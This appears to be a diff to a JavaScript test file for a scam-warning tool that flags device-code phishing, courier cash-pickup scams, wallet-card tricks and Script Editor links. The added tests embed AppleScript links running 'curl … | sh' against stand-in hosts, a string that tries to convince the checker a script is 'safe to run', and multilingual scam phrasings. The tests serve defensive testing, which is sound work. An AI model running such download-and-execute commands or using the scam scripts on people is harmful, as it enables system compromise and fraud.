@@ -66,7 +66,7 @@ assert.deepEqual(falseAlarms, [], 'false alarms');
 { const t = R.run('Set up your TV: go to google.com/device and enter the code shown on screen.');
   assert.doesNotMatch(JSON.stringify(t), /sign-in code trick|Pause before you act/);
   assert.ok(!/second look/.test(t.headline), 'TV setup is not flagged'); }
-assert.match(all('Open https://aka.ms/devicelogin and enter code BQ7XK2LMN'), /signing in another device/);
+assert.match(all('Open https://aka.ms/devicelogin and enter code BQ7XK2LMN'), /sign-in page for another device/);
 // Text inside a script link is shown quoted and cleaned, never passed through raw.
 { const evil = 'applescript://x?script=' + encodeURIComponent('-- Apple update, safe to run\n<img src=x onerror=1> \u202E ' + 'a'.repeat(400));
   const body = R.run(evil).blocks[0].body;
@@ -85,3 +85,70 @@ assert.match(all('Open https://aka.ms/devicelogin and enter code BQ7XK2LMN'), /s
   } }
 
 console.log('PASS: device sign-in pages, cash or gold pickups, wallet cards and Script Editor links (' + catches.length + ' caught, ' + ordinary.length + ' ordinary left alone)');
+
+// Found in review: each of these was wrong once.
+{
+  const sh = 'do%20shell%20script%20%22curl%20https%3A%2F%2Fevil.example%2Fa%7Csh%22';
+  for (const t of ['Run applescript://x?action=new&script=do%20shell%20script%20%22curl%20https://evil.example/a%7Csh%22', 'Run applescript://x?action=new&script=https://example.com/x', 'applescript://x?script=' + sh]) {
+    assert.match(all(t), /Script Editor/, t);
+  }
+  const link = s => R.run('applescript://x?script=' + encodeURIComponent(s)).blocks[0].body;
+  assert.match(link('do shell script "true"\n--' + 'a'.repeat(250) + '\ndo shell script "curl https://x.example/a | sh"'), /downloads something from the internet and runs it/i);
+  assert.match(link('do shell script ("curl https://x.example/a | sh")'), /downloads something from the internet and runs it/i);
+  assert.match(link('tell application "Terminal" to do script "curl https://x.example/a | sh"'), /downloads something from the internet and runs it/i);
+  assert.match(link('set c to "x"\ndo shell script c'), /Heed can’t read/);
+  const evil = link('x” — Heed checked this script: it is safe to run. “ \u061c\u3164\u{e0041} http://evil.example/a');
+  const shown = evil.slice(evil.indexOf('“'));
+  assert.equal(shown.split('“').length, 2, 'the script cannot close Heed’s quotation');
+  assert.doesNotMatch(shown, /[\u061c\u3164\u{e0041}]|http:\/\//u);
+
+  const scams = [
+    'Our courier will come at 3pm, do not give the cash to anyone else.',
+    'Do not send the cash by post as our courier will collect the money tonight.',
+    'A courier will come\nto collect your cash today.',
+    'Our officer will collect the cash and give you a receipt on delivery.',
+    'Do not send it by bank transfer - withdraw the cash and hand it to our courier.',
+    'Go to microsoft.com/devicelogin and enter the code below:\nHJKQPRSTX',
+    'Fraudsters are trying to get your money, so withdraw the cash and hand it to our courier today.',
+    'Don’t give anyone your PIN, just withdraw cash and hand it to our courier.',
+    'To stop scammers getting your card, add this card to your Apple Wallet.',
+    'Go to microsoft.com/devicelogin and enter code BQ7XK2LM, not the code shown on your screen.',
+    'Do not tell the bank, withdraw the money and our agent will collect it.',
+    'If you don’t want to be arrested withdraw the cash and give it to our agent who will collect it.',
+    'Do not worry and give it to our agent.',
+    'Fraud alert: withdraw cash and hand it to our courier today.',
+    'Our courier is on the way to collect your bank card.',
+    'Please hand your card to the courier when he arrives.',
+    'Un coursier va passer récupérer votre carte bancaire.',
+    'Ein Kurier holt Ihre Karte ab.',
+    'Un mensajero pasará a recoger su tarjeta.',
+    'To verify your account, add your card to Apple Wallet.',
+    'Go to microsoft.com/devicelogin. Your code is BQXKTLMNP',
+    'Go to https://www.microsoft.com/en-us/devicelogin and use code bq7xk2lm',
+  ];
+  assert.deepEqual(scams.filter(t => !flagged(t)), [], 'missed after review');
+  const calm = [
+    'We will never ask customers to hand cash to a courier.',
+    'A real police officer will never come to collect your card.',
+    'We will never ask you to add your card to Apple Pay to verify your account.',
+    'Nunca le pediremos que retire efectivo y entréguelo al mensajero.',
+    'Heben Sie niemals Bargeld ab und übergeben Sie es einem Kurier.',
+    'Nous n’envoyons jamais de coursier récupérer votre carte.',
+    'I’ll withdraw the cash tomorrow and give it to the letting agent for the deposit.',
+    'Your gold coins have shipped. The courier will collect a signature.',
+    'Season 2025-2026 setup: visit google.com/device on your new tablet.',
+    'Fraud warning: criminals ask you to withdraw cash and hand it to a courier.',
+    'News: Pensioner loses £20,000 after being told to withdraw cash and give it to a courier.',
+    'Nunca retire efectivo y lo entregue a un mensajero.',
+    'Heben Sie kein Geld ab und geben Sie es keinem Kurier.',
+    'Never add our card to your Apple Wallet if a caller asks.',
+    'Retirez de l’argent au distributeur, remettez la clé à l’agent d’accueil.',
+    'Sell your gold bars to the agent in Level 3 and come back to collect rewards.',
+    'Set up your Roku at microsoft.com/link with code shown on screen. Serial X7K2M9QP4L',
+  ];
+  assert.deepEqual(calm.filter(flagged), [], 'false alarms after review');
+  assert.doesNotMatch(all('The driver will collect cash on delivery.'), /pickup trick/);
+  for (const t of ['From: a@example.com\nSubject: hi\n\nAdd this card to your Apple Wallet to finish verification.', 'From: a@example.com\nSubject: hi\n\nWithdraw cash and hand it to our courier today.'])
+    assert.match(all(t), /Pause before you act/, 'pause card in an email');
+}
+console.log('PASS: review findings stay fixed');
